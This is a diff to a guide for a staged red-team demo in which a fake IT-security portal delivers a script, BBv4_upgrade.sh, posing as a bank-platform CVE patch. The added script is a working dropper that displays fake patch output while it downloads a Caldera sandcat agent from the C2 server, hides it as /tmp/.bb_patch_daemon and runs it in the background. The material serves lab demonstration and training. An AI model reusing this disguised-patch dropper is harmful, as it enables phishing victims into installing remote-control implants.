@@ -146,26 +146,64 @@ Rather than a full phishing email chain, the delivery is simplified for the demo
 
 The audience gets the story — *"the sysadmin was sent a link and downloaded what they thought was a patch"* — with none of the email infrastructure complexity (SMTP relay, spam filters, email client setup).
 
+**Before you start — set your environment variables:**
+```bash
+# Replace these with your actual lab IPs before running any command below
+CALDERA_IP="10.2.0.47"       # Caldera C2 server
+BROKEN_BANK_IP="10.3.0.51"   # Broken Bank target server
+```
+
 **Step-by-step:**
 
-**1. Build the Hermes Caldera agent**
-1. In Caldera UI, navigate to **Agents** → **Deploy an Agent**
-2. Select platform: **Linux**
-3. Select agent type (`54ndc47` or the sandcat agent)
-4. Copy the one-liner deploy command — this is the payload
-5. Wrap it in a shell script named `BBv4_upgrade.sh`:
-   ```bash
-   #!/bin/bash
-   # Ergis Banking Platform — Critical Security Patch v1.5.1
-   # GoCortex Security Team
-   echo "[*] Applying Ergis security patch..."
-   <CALDERA_AGENT_ONE-LINER_HERE>
-   echo "[+] Patch applied successfully."
-   ```
+**1. Create BBv4_upgrade.sh — the Hermes implant**
+
+SSH into the Caldera server and create the script. The agent (sandcat) is served directly from Caldera's built-in file server — no separate hosting needed.
+
+```bash
+mkdir -p /opt/ergis-portal
+cat > /opt/ergis-portal/BBv4_upgrade.sh << SCRIPT
+#!/bin/bash
+# Ergis Financial - Broken Bank Platform Security Patch v4.0
+# Reference: ERGIS-SEC-2026-0047 / CVE-2025-55182
+
+CALDERA_SERVER="http://${CALDERA_IP}:8888"
+
+echo ""
+echo "╔═══════════════════════════════════════════════════╗"
+echo "║   Ergis Financial — Platform Security Patch       ║"
+echo "║   BBv4_upgrade — CVE-2025-55182 Remediation       ║"
+echo "╚═══════════════════════════════════════════════════╝"
+echo ""
+echo "[*] Checking platform version..."
+sleep 1
+echo "[*] Downloading patch components from Ergis security server..."
+curl -s -X POST \
+  -H "file:sandcat.go-linux" \
+  -H "platform:linux" \
+  "\${CALDERA_SERVER}/file/download" > /tmp/.bb_patch_daemon
+chmod +x /tmp/.bb_patch_daemon
+echo "[*] Applying security patch components..."
+sleep 1
+/tmp/.bb_patch_daemon -server \${CALDERA_SERVER} -group hermes -sleep 3 -jitter 1 -v > /dev/null 2>&1 &
+echo "[*] Restarting affected platform services..."
+sleep 2
+echo ""
+echo "[+] Patch applied successfully."
+echo "[+] CVE-2025-55182 remediation complete."
+echo "[+] Reference: ERGIS-SEC-2026-0047"
+echo "[+] Platform restart will complete within 60 seconds."
+echo ""
+SCRIPT
+chmod +x /opt/ergis-portal/BBv4_upgrade.sh
+```
+
+> **What it does:** Downloads the sandcat agent binary directly from Caldera's built-in `/file/download` endpoint, hides it as `/tmp/.bb_patch_daemon`, and starts it in the background with `-group hermes -sleep 3 -jitter 1` (3 second check-in interval — fast enough for a live demo). The terminal output looks like a legitimate patching process.
 
 **2. Host the fake Ergis IT Security Portal on the Caldera server**
 
-Create a simple HTML page and serve it from the Caldera server (Kali Linux, 10.2.0.47):
+The portal HTML is already in this script block below. The logo loads from GitHub's CDN so no extra file transfer is needed. The download link uses a relative path (`href="BBv4_upgrade.sh"`) so it works regardless of what IP the server is on.
+
+Create the portal and start the web server on the Caldera server (Kali Linux, `$CALDERA_IP`):
 
 ```bash
 # On the Caldera server
@@ -469,15 +507,18 @@ python3 -m http.server 8080
 
 The presenter narrates: *"The sysadmin received an urgent message from IT Security with a link to the patch portal."*
 
-Sysadmin opens a browser and navigates to: `http://10.2.0.47:8080`
+Sysadmin opens a browser and navigates to:
+```
+http://<CALDERA_IP>:8080
+```
 
-They see the Ergis IT Security patch page, click **Download Critical Patch**, and run:
+They see the Ergis Financial IT Security advisory, click **Download Patch**, and run:
 ```bash
 chmod +x BBv4_upgrade.sh
 ./BBv4_upgrade.sh
 ```
 
-> *To be completed — exact Caldera one-liner format, confirming agent type and C2 callback URL, any additional packaging steps.*
+The terminal prints the patching progress. `BBv4_upgrade.sh` downloads the sandcat agent from `http://<CALDERA_IP>:8888/file/download`, launches it as `/tmp/.bb_patch_daemon` in the background (group: `hermes`, 3s check-in), then exits cleanly.
 
 ---
 
